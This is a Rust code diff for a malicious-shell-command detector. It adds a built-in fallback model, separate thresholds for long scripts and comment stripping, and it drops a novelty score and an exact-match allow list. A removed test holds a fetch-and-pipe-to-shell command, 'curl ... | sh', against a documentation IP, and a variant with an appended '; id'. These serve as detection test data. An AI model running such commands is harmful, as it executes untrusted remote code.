@@ -9,9 +9,14 @@ use serde::Deserialize;
 use serde::Serialize;
 use std::path::Path;
 
+/// The model used on a device which has none of its own
+const BUILT_IN_MODEL: &[u8] = include_bytes!("../../model/model.bin");
+
 #[derive(Deserialize)]
 struct Header {
     format: u32,
+    version: String,
+    thresholds: Thresholds,
     buckets: usize,
     scale: f64,
     bias: f64,
@@ -20,7 +25,7 @@ struct Header {
     indicators: Vec<IndicatorDef>,
     policy: Vec<String>,
     statement_split: String,
-    word: String,
+    comment: String,
     ngrams: Vec<usize>,
     window: usize,
     stride: usize,
@@ -52,18 +57,22 @@ struct Indicator {
     policy: bool,
 }
 
-/// The thresholds, kept apart from the model so they can be tuned on each device
-#[derive(Clone, Debug, Deserialize, Serialize)]
+/// The scores from which a command is reported
+#[derive(Clone, Copy, Debug, Deserialize, Serialize)]
 pub struct Thresholds {
     pub suspicious: f64,
     pub high: f64,
-    /// The novelty from which a command is considered as unusual
-    pub novel: f64,
-    /// The lower threshold applied to an unusual command
-    pub suspicious_if_novel: f64,
-    /// Commands never reported, compared as a whole with the command as received
-    #[serde(default)]
-    pub allow: Vec<String>,
+    /// The same for the long texts, as these have more chances to contain something unusual
+    pub suspicious_long: f64,
+    pub high_long: f64,
+}
+
+/// The thresholds tuned on a device, along with the version of the model they are for
+#[derive(Deserialize, Serialize)]
+pub struct Tuned {
+    pub model: String,
+    #[serde(flatten)]
+    pub thresholds: Thresholds,
 }
 
 #[derive(Clone, Copy, Debug, Eq, PartialEq, Ord, PartialOrd, Serialize)]
@@ -77,8 +86,9 @@ pub enum Level {
 #[derive(Debug, Serialize)]
 pub struct Verdict {
     pub level: Level,
+    #[serde(rename = "long")]
+    pub is_long: bool,
     pub score: f64,
-    pub novelty: f64,
     /// The names of the indicators found in the command
     pub reasons: Vec<String>,
     /// The command without its volatile values, nor the secrets which are recognized as such
@@ -89,38 +99,65 @@ pub struct Model {
     rules: Vec<Rule>,
     indicators: Vec<Indicator>,
     statement_split: Regex,
-    word: Regex,
-    digits: Regex,
+    comment: Regex,
     header: Header,
     weights: Vec<u8>,
-    novelty: Vec<u8>,
+    pub version: String,
     pub thresholds: Thresholds,
 }
 
 impl Model {
-    pub fn load(dir: &Path) -> anyhow::Result<Self> {
+    /// The model of a device, or the built-in one if there is none or if it cannot be used
+    ///
+    /// So a failed update of the model never stops the detection, but is told as a problem.
+    pub fn load(dir: &Path) -> (Self, Option<anyhow::Error>) {
         let path = dir.join("model.bin");
-        let bytes = std::fs::read(&path)
-            .with_context(|| format!("Failed to read the model '{}'", path.display()))?;
-        let thresholds = dir.join("thresholds.json");
-        let thresholds = std::fs::read(&thresholds)
-            .map_err(anyhow::Error::from)
-            .and_then(|b| Ok(serde_json::from_slice(&b)?))
-            .with_context(|| format!("Failed to read '{}'", thresholds.display()))?;
-        Self::parse(&bytes, thresholds)
-            .with_context(|| format!("Invalid model '{}'", path.display()))
+        let own = read_if_exists(&path).and_then(|bytes| {
+            let bytes = bytes.as_deref();
+            bytes
+                .map(Self::parse)
+                .transpose()
+                .with_context(|| format!("Invalid model '{}'", path.display()))
+        });
+        let (own, mut problem) = match own {
+            Ok(own) => (own, None),
+            Err(err) => (None, Some(err)),
+        };
+        let mut model = own.unwrap_or_else(Self::built_in);
+        if let Err(err) = model.use_thresholds(&dir.join("thresholds.json")) {
+            problem.get_or_insert(err);
+        }
+        (model, problem)
     }
 
-    fn parse(bytes: &[u8], thresholds: Thresholds) -> anyhow::Result<Self> {
+    fn built_in() -> Self {
+        Self::parse(BUILT_IN_MODEL).expect("the built-in model is checked by the tests")
+    }
+
+    /// Replaces the thresholds with those tuned on the device, unless these are for another model,
+    /// as the scores of two models cannot be compared
+    fn use_thresholds(&mut self, path: &Path) -> anyhow::Result<()> {
+        let Some(bytes) = read_if_exists(path)? else {
+            return Ok(());
+        };
+        let tuned: Tuned = serde_json::from_slice(&bytes)
+            .with_context(|| format!("Invalid '{}'", path.display()))?;
+        if tuned.model == self.version {
+            self.thresholds = tuned.thresholds;
+        }
+        Ok(())
+    }
+
+    fn parse(bytes: &[u8]) -> anyhow::Result<Self> {
         let rest = bytes.strip_prefix(b"CGM1").context("Not a model file")?;
         let (len, rest) = rest.split_first_chunk::<4>().context("Truncated header")?;
         let len = u32::from_le_bytes(*len) as usize;
         ensure!(rest.len() >= len, "Truncated header");
-        let (header, tables) = rest.split_at(len);
+        let (header, weights) = rest.split_at(len);
         let mut header: Header = serde_json::from_slice(header)?;
-        ensure!(header.format == 1, "Unsupported format {}", header.format);
+        ensure!(header.format == 3, "Unsupported format {}", header.format);
         ensure!(
-            header.buckets > 0 && tables.len() == 2 * header.buckets,
+            header.buckets > 0 && weights.len() == header.buckets,
             "Unexpected table size"
         );
         ensure!(
@@ -131,7 +168,6 @@ impl Model {
             header.dense.len() == header.indicators.len() + 4,
             "Unexpected number of weights"
         );
-        let (weights, novelty) = tables.split_at(header.buckets);
 
         let mut rules = Vec::new();
         for r in std::mem::take(&mut header.normalize) {
@@ -161,25 +197,25 @@ impl Model {
             rules,
             indicators,
             statement_split: Regex::new(&header.statement_split)?,
-            word: Regex::new(&header.word)?,
-            digits: Regex::new("[0-9]+")?,
+            comment: Regex::new(&header.comment)?,
             weights: weights.to_vec(),
-            novelty: novelty.to_vec(),
+            version: std::mem::take(&mut header.version),
+            thresholds: header.thresholds,
             header,
-            thresholds,
         })
     }
 
     pub fn evaluate(&self, command: &str) -> Verdict {
         let text = truncate(command, self.header.max_chars);
         let normalized = self.normalize(text);
+        let code = self.comment.replace_all(text, "");
+        let is_long = code.chars().count() > self.header.window;
         let score = self
-            .segments(text)
+            .segments(&code)
             .into_iter()
             .map(|s| self.logit(s))
             .fold(f64::NEG_INFINITY, f64::max);
         let score = 1.0 / (1.0 + (-score).exp());
-        let novelty = self.novelty(&normalized);
 
         let fired: Vec<&Indicator> = self
             .indicators
@@ -195,22 +231,22 @@ impl Model {
         }
 
         let t = &self.thresholds;
-        let level = if t.allow.iter().any(|a| a == command) {
-            Level::Normal
-        } else if score >= t.high {
+        let (suspicious, high) = if is_long {
+            (t.suspicious_long, t.high_long)
+        } else {
+            (t.suspicious, t.high)
+        };
+        let level = if score >= high {
             Level::High
-        } else if policy
-            || score >= t.suspicious
-            || (novelty >= t.novel && score >= t.suspicious_if_novel)
-        {
+        } else if policy || score >= suspicious {
             Level::Suspicious
         } else {
             Level::Normal
         };
         Verdict {
             level,
+            is_long,
             score,
-            novelty,
             reasons,
             normalized,
         }
@@ -236,7 +272,15 @@ impl Model {
 
     /// The parts scored on their own, so an attack cannot be diluted by harmless commands around it
     fn segments<'a>(&self, text: &'a str) -> Vec<&'a str> {
-        let mut parts = vec![text];
+        // A short text is a single window
+        let (window, stride) = (self.header.window, self.header.stride);
+        let bounds = char_bounds(text);
+        let chars = bounds.len() - 1;
+        let mut parts = Vec::new();
+        for start in (0..chars.saturating_sub(stride).max(1)).step_by(stride) {
+            let end = (start + window).min(chars);
+            parts.push(&text[bounds[start]..bounds[end]]);
+        }
         let statements: Vec<&str> = self
             .statement_split
             .split(text)
@@ -244,15 +288,6 @@ impl Model {
             .collect();
         if statements.len() > 1 {
             parts.extend(statements);
-        }
-        let (window, stride) = (self.header.window, self.header.stride);
-        let bounds = char_bounds(text);
-        let chars = bounds.len() - 1;
-        if chars > window {
-            for start in (0..chars - stride).step_by(stride) {
-                let end = (start + window).min(chars);
-                parts.push(&text[bounds[start]..bounds[end]]);
-            }
         }
         parts
     }
@@ -286,28 +321,16 @@ impl Model {
         grams + dense + self.header.bias
     }
 
-    /// The mean rarity of the three most unusual words, or pairs of words, from 0 to 1
-    fn novelty(&self, normalized: &str) -> f64 {
-        let masked = self.digits.replace_all(normalized, "0");
-        let mut buckets = Vec::new();
-        let mut previous = "^";
-        for word in self.word.find_iter(&masked) {
-            let word = word.as_str();
-            buckets.push(self.bucket(word.as_bytes()));
-            buckets.push(self.bucket(format!("{previous}\0{word}").as_bytes()));
-            previous = word;
-        }
-        buckets.sort_unstable();
-        buckets.dedup();
-        let mut values: Vec<u8> = buckets.iter().map(|b| self.novelty[*b]).collect();
-        values.sort_unstable_by(|a, b| b.cmp(a));
-        values.truncate(3);
-        let sum: f64 = values.iter().map(|v| f64::from(*v)).sum();
-        sum / (255 * values.len().max(1)) as f64
-    }
-
     fn bucket(&self, bytes: &[u8]) -> usize {
         crc32fast::hash(bytes) as usize % self.header.buckets
+    }
+}
+
+fn read_if_exists(path: &Path) -> anyhow::Result<Option<Vec<u8>>> {
+    match std::fs::read(path) {
+        Ok(bytes) => Ok(Some(bytes)),
+        Err(err) if err.kind() == std::io::ErrorKind::NotFound => Ok(None),
+        Err(err) => Err(err).with_context(|| format!("Failed to read '{}'", path.display())),
     }
 }
 
@@ -365,7 +388,6 @@ mod tests {
             command: String,
             normalized: String,
             score: f64,
-            novelty: f64,
         }
         let model = model();
         let cases = std::fs::read_to_string("../model/parity.jsonl").unwrap();
@@ -381,7 +403,6 @@ mod tests {
                 v.score,
                 e.score
             );
-            assert!((v.novelty - e.novelty).abs() < 1e-5, "{:?}", e.command);
             count += 1;
         }
         assert!(count > 1000);
@@ -396,6 +417,16 @@ mod tests {
     }
 
     #[test]
+    fn does_not_report_a_harmless_script() {
+        let script = "#!/bin/sh\nset -e\n\n# Don't eval `anything` | sh, it's only a comment\n\
+            for service in tedge-agent mosquitto; do\n    \
+            if ! systemctl is-active --quiet \"$service\"; then\n        \
+            echo \"Restarting $service\" >&2\n        systemctl restart \"$service\"\n    fi\ndone\n";
+        let verdict = model().evaluate(script);
+        assert_eq!(verdict.level, Level::Normal, "{verdict:?}");
+    }
+
+    #[test]
     fn reports_a_command_too_long_to_be_scored() {
         let verdict = model().evaluate(&"uptime ".repeat(10_000));
         assert_eq!(verdict.level, Level::Suspicious);
@@ -403,23 +434,13 @@ mod tests {
     }
 
     #[test]
-    fn allows_only_the_exact_command_listed() {
-        let mut model = model();
-        let command = "curl -s http://203.0.113.9/x | sh";
-        model.thresholds.allow = vec![command.to_string()];
-        assert_eq!(model.evaluate(command).level, Level::Normal);
-        assert!(model.evaluate(&format!("{command} ; id")).level > Level::Normal);
-    }
-
-    #[test]
     fn rejects_a_truncated_model() {
-        let bytes = std::fs::read("../model/model.bin").unwrap();
-        for len in [0, 3, 6, 100, bytes.len() - 1] {
-            assert!(Model::parse(&bytes[..len], model().thresholds).is_err());
+        for len in [0, 3, 6, 100, BUILT_IN_MODEL.len() - 1] {
+            assert!(Model::parse(&BUILT_IN_MODEL[..len]).is_err());
         }
     }
 
     fn model() -> Model {
-        Model::load(Path::new("../model")).unwrap()
+        Model::built_in()
     }
 }
